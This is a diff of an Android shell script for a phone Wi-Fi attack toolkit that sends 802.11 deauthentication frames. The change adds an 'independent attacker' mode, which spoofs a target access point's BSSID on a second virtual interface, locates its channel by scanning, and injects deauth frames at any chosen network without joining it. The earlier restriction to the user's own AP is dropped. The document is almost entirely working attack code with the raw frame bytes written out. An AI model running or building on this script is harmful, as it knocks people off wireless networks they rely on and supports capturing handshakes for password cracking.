@@ -1,42 +1,49 @@
 #!/system/bin/sh
-# hp_deauth <dest-mac|ff:ff:ff:ff:ff:ff> <count> - deauth clients of YOUR associated AP.
-# Works ONLY in associated STA mode (monitor personality has no TX - firmware limit).
-# Source MAC = the AP we are associated to (a known peer), so the firmware radiates it.
-DEST="${1:-ff:ff:ff:ff:ff:ff}"; COUNT="${2:-5}"
+# hp_deauth <dest-mac|ff:ff:ff:ff:ff:ff> <count> [target-bssid] - deauth clients, auto-mode:
+#  - ASSOCIATED (or SCC capture running): no-ROC path, src = the live associated AP. Safe to
+#    repeat, and coexists with a running capture (handshake).
+#  - NOT associated: INDEPENDENT attacker - add a 2nd vif with MAC = target BSSID (fakes the
+#    AP, no join), find the channel with a passive scan, deauth via ROC. No network joined.
+# Source MAC is always the AP's BSSID (a known peer either way), so the firmware radiates it.
+DEST="${1:-ff:ff:ff:ff:ff:ff}"; COUNT="${2:-5}"; ARGBSSID="$3"
 K=/data/local/nhsystem/kali-arm64
 [ "$COUNT" -gt 0 ] 2>/dev/null || COUNT=10
 [ "$COUNT" -gt 64 ] 2>/dev/null && COUNT=64
-# 1. leave monitor if we are in it (TX needs the STA personality)
-if [ "$(iw dev 2>/dev/null | grep -c Interface)" = "0" ]; then
-  [ -f /data/adb/hp_mon_watch.pid ] && kill "$(cat /data/adb/hp_mon_watch.pid 2>/dev/null)" 2>/dev/null
-  rm -f /data/adb/hp_mon_watch.pid
-  /data/adb/hp_mon_exit >/dev/null 2>&1
-fi
-# 2. associate to your own AP (via stored conf) if not already connected
-if ! iw dev wlan0 link 2>/dev/null | grep -qi "Connected to"; then
-  ip link set wlan0 up
-  chmod 644 "$K/root/wpa_nc.conf" 2>/dev/null
-  chroot "$K" /sbin/wpa_supplicant -B -i wlan0 -Dnl80211 -c /root/wpa_nc.conf >/dev/null 2>&1
-  chmod 600 "$K/root/wpa_nc.conf" 2>/dev/null
-  i=0; while [ "$i" -lt 20 ]; do
-    iw dev wlan0 link 2>/dev/null | grep -qi "Connected to" && break
-    sleep 1; i=$((i+1))
-  done
-fi
-BSSID=$(iw dev wlan0 link 2>/dev/null | grep -oiE "([0-9a-f]{2}:){5}[0-9a-f]{2}" | head -1)
-[ -z "$BSSID" ] && { echo "[hp] not associated - deauth needs a connection to your own AP"; exit 1; }
-# 3. build deauth frame: chan byte 0 (no-ROC, current channel) + 802.11 deauth, reason 7
 hexmac() { echo "$1" | tr 'A-F' 'a-f' | sed 's/^/\\x/; s/:/\\x/g'; }
+
+if iw dev wlan0 link 2>/dev/null | grep -qi "Connected to"; then
+  # ---- associated / SCC path: no-ROC (chan byte 0), src = live AP ----
+  BSSID=$(iw dev wlan0 link 2>/dev/null | grep -oiE "([0-9a-f]{2}:){5}[0-9a-f]{2}" | head -1)
+  CHANBYTE="\x00"; SLEEP=1; MODE="associated(no-ROC)"
+else
+  # ---- independent path: no join, fake the AP with a 2nd vif + ROC ----
+  BSSID=$(echo "$ARGBSSID" | tr 'A-F' 'a-f')
+  [ -z "$BSSID" ] && { echo "[hp] independent deauth needs the target AP (-a <bssid>)"; exit 1; }
+  # leave con_mode=4 monitor if active (independent path uses the normal STA driver)
+  if [ "$(iw dev 2>/dev/null | grep -c Interface)" = "0" ]; then
+    [ -f /data/adb/hp_mon_watch.pid ] && kill "$(cat /data/adb/hp_mon_watch.pid 2>/dev/null)" 2>/dev/null
+    rm -f /data/adb/hp_mon_watch.pid
+    /data/adb/hp_mon_exit >/dev/null 2>&1
+  fi
+  ip link set wlan0 up 2>/dev/null
+  # channel via a short, time-bounded scan (no join); falls back to 3 if it stalls/empty.
+  # (bare `iw scan` can block for a long time on this firmware, so cap it with timeout.)
+  CH=$(timeout 8 iw dev wlan0 scan 2>/dev/null | awk -v b="$BSSID" 'BEGIN{IGNORECASE=1} /^BSS/{cur=$2} /DS Parameter set|primary channel/{if(index(tolower(cur),b)){for(i=1;i<=NF;i++)if($i ~ /^[0-9]+$/)c=$i}} END{print c}')
+  [ "$CH" -ge 1 ] 2>/dev/null && [ "$CH" -le 14 ] 2>/dev/null || CH=3
+  # 2nd vif, MAC = target BSSID = register the AP as a self-STA (the independent-attacker trick)
+  iw dev vif1 del 2>/dev/null
+  iw dev wlan0 interface add vif1 type managed 2>/dev/null
+  ip link set vif1 address "$BSSID" 2>/dev/null
+  ip link set vif1 up 2>/dev/null
+  sleep 1
+  CHANBYTE=$(printf '\\x%02x' "$CH"); SLEEP=3; MODE="independent(vif1,ROC,ch$CH,no-join)"
+fi
+
 B=$(hexmac "$BSSID"); D=$(hexmac "$DEST")
-FRAME="\x00\xc0\x00\x00\x00${D}${B}${B}\x00\x00\x07\x00"
-# hp_shoot needs the whole frame in ONE write() (printf dribbles byte-by-byte and the
-# handler then sees count<25 -> EINVAL). Stage to a file, push with dd (single write).
-TMP=/data/local/tmp/hp_frame.bin
-printf "$FRAME" > "$TMP"
-# 4. fire COUNT single-shots, spaced ~1s (no ROC => safe to repeat)
+printf "${CHANBYTE}\xc0\x00\x00\x00${D}${B}${B}\x00\x00\x07\x00" > /data/local/tmp/hp_frame.bin
 n=0; while [ "$n" -lt "$COUNT" ]; do
-  dd if="$TMP" of=/proc/hp_shoot bs=4096 2>/dev/null
-  n=$((n+1)); sleep 1
+  dd if=/data/local/tmp/hp_frame.bin of=/proc/hp_shoot bs=4096 2>/dev/null
+  n=$((n+1)); sleep "$SLEEP"
 done
-rm -f "$TMP"
-echo "[hp] sent $COUNT deauth frames: AP $BSSID -> $DEST"
+rm -f /data/local/tmp/hp_frame.bin
+echo "[hp] $MODE: sent $COUNT deauth frames: AP $BSSID -> $DEST"
